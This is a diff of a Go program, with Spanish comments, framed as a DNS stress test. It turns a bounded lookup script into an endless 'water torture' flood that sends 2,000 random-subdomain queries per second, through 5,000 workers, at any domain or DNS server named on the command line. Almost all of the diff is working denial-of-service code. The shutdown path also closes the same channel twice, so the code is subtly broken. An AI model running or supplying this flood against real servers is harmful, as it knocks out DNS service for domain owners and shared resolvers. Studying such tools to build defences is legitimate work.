@@ -1,8 +1,8 @@
-// prueba de estress al autoritativo de dominio 
+// Prueba de estrés al autoritativo de dominio
 // go run watertorture.com dominio.com
-// Monitor en otra consola en paralelo: 
+// Monitor en otra consola en paralelo:
 // sudo tcpdump -i any -nn -l 'udp port 53' | grep --line-buffered 'hackingyseguridad.com'
-// (R)  hackingyseguridad.com  2026
+// (R) hackingyseguridad.com 2026
 
 package main
 
@@ -12,8 +12,10 @@ import (
 	"math/rand"
 	"net"
 	"os"
+	"os/signal"
 	"sync"
 	"sync/atomic"
+	"syscall"
 	"time"
 )
 
@@ -21,8 +23,8 @@ const (
 	// Número de consultas concurrentes
 	concurrency = 5000
 
-	// Número total de consultas
-	totalQueries = 10000
+	// QPS objetivo (peticiones por segundo)
+	targetQPS = 2000
 
 	// Tiempo de espera por consulta
 	queryTimeout = 2 * time.Second
@@ -39,98 +41,161 @@ func randomSubdomain(length int) string {
 }
 
 func main() {
-	// Verificar que se haya pasado el dominio como argumento
 	if len(os.Args) < 2 {
-		fmt.Fprintf(os.Stderr, "Uso: go run watertorture.go <dominio>\n")
-		fmt.Fprintf(os.Stderr, "Ejemplo: go run watertorture.go hackingyseguridad.com\n")
+		fmt.Fprintf(os.Stderr, "Uso: %s <dominio.com> [servidor_dns:53]\n", os.Args[0])
 		os.Exit(1)
 	}
+	domain := os.Args[1]
 
-	baseDomain := os.Args[1]
-
-	// Validar que el dominio no esté vacío
-	if baseDomain == "" {
-		fmt.Fprintln(os.Stderr, "Error: el dominio no puede estar vacío")
-		os.Exit(1)
+	// Servidor DNS objetivo (por defecto el propio dominio)
+	server := domain
+	if len(os.Args) >= 3 {
+		server = os.Args[2]
+	}
+	if _, _, err := net.SplitHostPort(server); err != nil {
+		server = net.JoinHostPort(server, "53")
 	}
 
-	fmt.Printf("Dominio objetivo: %s\n", baseDomain)
-	fmt.Printf("Concurrencia: %d\n", concurrency)
-	fmt.Printf("Total de consultas: %d\n", totalQueries)
-	fmt.Println("Iniciando prueba...")
-	fmt.Println()
+	fmt.Printf("Objetivo: %s (servidor DNS: %s)\n", domain, server)
+	fmt.Printf("QPS objetivo: %d | Concurrencia: %d | Consultas: INFINITAS\n", targetQPS, concurrency)
+	fmt.Println("Ctrl+C para detener...")
 
-	// Inicializar semilla aleatoria
-	rand.Seed(time.Now().UnixNano())
+	ctx, cancel := context.WithCancel(context.Background())
+	defer cancel()
 
-	// Contador de consultas completadas
-	var completed int64
+	// Rate limiter: ticker a 2000 QPS (1 tick cada 500µs)
+	interval := time.Second / time.Duration(targetQPS)
+	ticker := time.NewTicker(interval)
+	defer ticker.Stop()
 
-	// Contador de errores NXDOMAIN (esperados)
-	var nxdomain int64
+	var (
+		sent   uint64
+		errors uint64
+		wg     sync.WaitGroup
+	)
 
-	// Contador de otros errores
-	var otherErrors int64
+	// Canal de trabajos para limitar la concurrencia
+	jobs := make(chan struct{}, concurrency)
 
-	// Canal de espera
-	var wg sync.WaitGroup
-	wg.Add(concurrency)
-
-	// Registrar tiempo de inicio
-	start := time.Now()
-
-	// Iniciar workers concurrentes
+	// Lanzar workers
 	for i := 0; i < concurrency; i++ {
-		go func(workerID int) {
+		wg.Add(1)
+		go func() {
 			defer wg.Done()
-
-			// Cada worker procesa un número fijo de consultas
-			perWorker := totalQueries / concurrency
-			for j := 0; j < perWorker; j++ {
-				// Generar subdominio aleatorio (longitud 8-16)
-				sub := randomSubdomain(8 + rand.Intn(9))
-				fqdn := fmt.Sprintf("%s.%s", sub, baseDomain)
-
-				// Crear contexto con tiempo de espera
-				ctx, cancel := context.WithTimeout(context.Background(), queryTimeout)
-
-				// Realizar consulta DNS
-				_, err := net.DefaultResolver.LookupHost(ctx, fqdn)
-				cancel()
-
-				// Clasificar el resultado
-				if err != nil {
-					if dnsErr, ok := err.(*net.DNSError); ok {
-						if dnsErr.IsNotFound {
-							// NXDOMAIN esperado (nombre inexistente)
-							atomic.AddInt64(&nxdomain, 1)
-						} else {
-							// Otro tipo de error (timeout, servidor no responde, etc.)
-							atomic.AddInt64(&otherErrors, 1)
-						}
-					} else {
-						atomic.AddInt64(&otherErrors, 1)
+			for {
+				select {
+				case <-ctx.Done():
+					return
+				case _, ok := <-jobs:
+					if !ok {
+						return
 					}
+					sub := randomSubdomain(12)
+					fqdn := sub + "." + domain
+					sendQuery(fqdn, server)
 				}
-
-				// Actualizar contador
-				atomic.AddInt64(&completed, 1)
 			}
-		}(i)
+		}()
 	}
 
-	// Esperar a que todos los workers terminen
+	// Productor: genera peticiones a 2000 QPS
+	go func() {
+		for {
+			select {
+			case <-ctx.Done():
+				close(jobs)
+				return
+			case <-ticker.C:
+				select {
+				case jobs <- struct{}{}:
+					atomic.AddUint64(&sent, 1)
+				default:
+					// Cola llena: descartamos para mantener el ritmo
+					atomic.AddUint64(&errors, 1)
+				}
+			}
+		}
+	}()
+
+	// Monitor de estadísticas
+	go func() {
+		t := time.NewTicker(1 * time.Second)
+		defer t.Stop()
+		var lastSent uint64
+		for {
+			select {
+			case <-ctx.Done():
+				return
+			case <-t.C:
+				s := atomic.LoadUint64(&sent)
+				e := atomic.LoadUint64(&errors)
+				fmt.Printf("[%s] Enviadas: %d (QPS: %d) | Errores: %d\n",
+					time.Now().Format("15:04:05"), s, s-lastSent, e)
+				lastSent = s
+			}
+		}
+	}()
+
+	// Esperar Ctrl+C
+	sigCh := make(chan os.Signal, 1)
+	signal.Notify(sigCh, os.Interrupt, syscall.SIGTERM)
+	<-sigCh
+
+	fmt.Println("\nDeteniendo...")
+	cancel()
+	close(jobs)
 	wg.Wait()
+	fmt.Println("Detenido.")
+}
 
-	// Calcular duración total y QPS
-	elapsed := time.Since(start)
-	qps := float64(totalQueries) / elapsed.Seconds()
+// Envía una consulta DNS UDP y espera respuesta (o timeout)
+func sendQuery(fqdn, server string) {
+	conn, err := net.DialTimeout("udp", server, queryTimeout)
+	if err != nil {
+		return
+	}
+	defer conn.Close()
+	conn.SetDeadline(time.Now().Add(queryTimeout))
 
-	// Mostrar resultados
-	fmt.Println("=== Resultados ===")
-	fmt.Printf("Consultas completadas: %d\n", atomic.LoadInt64(&completed))
-	fmt.Printf("NXDOMAIN (esperados): %d\n", atomic.LoadInt64(&nxdomain))
-	fmt.Printf("Otros errores (timeout/fallo): %d\n", atomic.LoadInt64(&otherErrors))
-	fmt.Printf("Tiempo total: %v\n", elapsed)
-	fmt.Printf("QPS aproximado: %.2f\n", qps)
+	// Construir paquete DNS mínimo (query A, recursion desired)
+	msg := buildDNSQuery(fqdn)
+	if _, err := conn.Write(msg); err != nil {
+		return
+	}
+	// Leer respuesta (no nos importa el contenido)
+	buf := make([]byte, 512)
+	conn.Read(buf)
+}
+
+// Construye una consulta DNS A para el nombre dado
+func buildDNSQuery(fqdn string) []byte {
+	// ID aleatorio
+	id := uint16(rand.Intn(65536))
+	// Flags: RD=1 (recursion desired)
+	flags := uint16(0x0100)
+	// QDCOUNT=1
+	qdcount := uint16(1)
+
+	msg := make([]byte, 0, 12+len(fqdn)+6)
+	msg = append(msg, byte(id>>8), byte(id))
+	msg = append(msg, byte(flags>>8), byte(flags))
+	msg = append(msg, byte(qdcount>>8), byte(qdcount))
+	// ANCOUNT, NSCOUNT, ARCOUNT = 0
+	msg = append(msg, 0, 0, 0, 0, 0, 0)
+
+	// QNAME: etiquetas
+	start := 0
+	for i := 0; i <= len(fqdn); i++ {
+		if i == len(fqdn) || fqdn[i] == '.' {
+			label := fqdn[start:i]
+			msg = append(msg, byte(len(label)))
+			msg = append(msg, []byte(label)...)
+			start = i + 1
+		}
+	}
+	msg = append(msg, 0) // raíz
+
+	// QTYPE=A (1), QCLASS=IN (1)
+	msg = append(msg, 0, 1, 0, 1)
+	return msg
 }
